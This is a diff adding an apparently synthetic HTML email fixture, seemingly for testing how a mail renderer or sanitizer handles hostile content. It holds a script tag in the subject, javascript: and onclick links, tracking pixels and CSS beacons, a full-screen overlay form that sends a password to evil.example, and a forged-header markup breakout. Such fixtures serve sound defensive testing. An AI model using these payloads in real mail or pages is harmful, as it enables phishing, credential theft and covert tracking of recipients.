@@ -1,0 +1,13 @@
+From: "Your Bank" <security@bank.example>
+To: you@example.com
+Subject: Verify now <script>window.__pwned=1</script>
+Date: Mon, 1 Jun 2026 08:00:00 +0000
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<p>Dear customer,</p><img src="https://tracker.example/open.gif?u=1" width="1" height="1">
+<div style="position:fixed;top:0;left:0;width:100vw;height:100vh;background:#fff;z-index:99999">Enter your password <form action="https://evil.example"><input type="password" name="p"><button>Go</button></form></div>
+<a href="javascript:window.__pwned=1">Verify</a> <a href="https://example.com/ok" onclick="window.__pwned=1">Fine</a>
+<table background="https://tracker.example/bg.png"><tr><td style="background-image:url(https://tracker.example/c.png)">cell</td></tr></table>
+</div></section><dl class="mail-hdr"><dt>From</dt><dd>ceo@bank.example (forged)</dd></dl>
+<p style="color:red">After.</p>
